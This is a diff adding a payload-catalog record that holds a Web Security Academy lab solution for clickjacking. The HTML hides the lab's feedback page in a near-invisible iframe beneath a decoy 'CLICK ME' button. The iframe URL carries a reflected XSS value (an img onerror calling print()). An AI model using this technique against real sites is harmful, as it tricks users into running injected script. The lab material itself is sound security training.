@@ -1,0 +1,19 @@
+id: wsa/clickjacking/lab-04/clickjacking-lab-04.html
+title: clickjacking-lab-04.html
+category: Payloads
+tool: null
+vuln_class: Clickjacking
+tags:
+- wsa
+- clickjacking
+- html
+source_repo: Web-Security-Academy-Series
+source_path: clickjacking/lab-04/clickjacking-lab-04.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/clickjacking/lab-04/clickjacking-lab-04.html
+source_license: GPL-3.0-or-later
+upstream_hash: 7da293dd62f543ba533ab1ca0f030a257b129282dfdd15919c9f89183ab3ada0
+ingest_hash: 98c23fb3e35d5d7a7ab315c682ca483ca239500431a86de309045bb6f9585046
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# clickjacking-lab-04.html\n\n```html\n<style>\n\n    iframe {\n       position: relative;\n       width: 1000px;\n       height: 10000px;\n       opacity: 0.000001;\n       z-index: 2;\n }\n \n    div {\n      position: absolute;\n      top: 810px;\n      left: 50px;\n      z-index: 1;\n }\n </style>\n \n <div>CLICK ME</div>\n \n <iframe src=\"https://0a6d009503025ca0c02a95fe00b600c8.web-security-academy.net/feedback?name=%3Cimg%20src=1%20onerror=print()%3E&email=test@test.ca&subject=test&message=test\"></iframe>\n```"
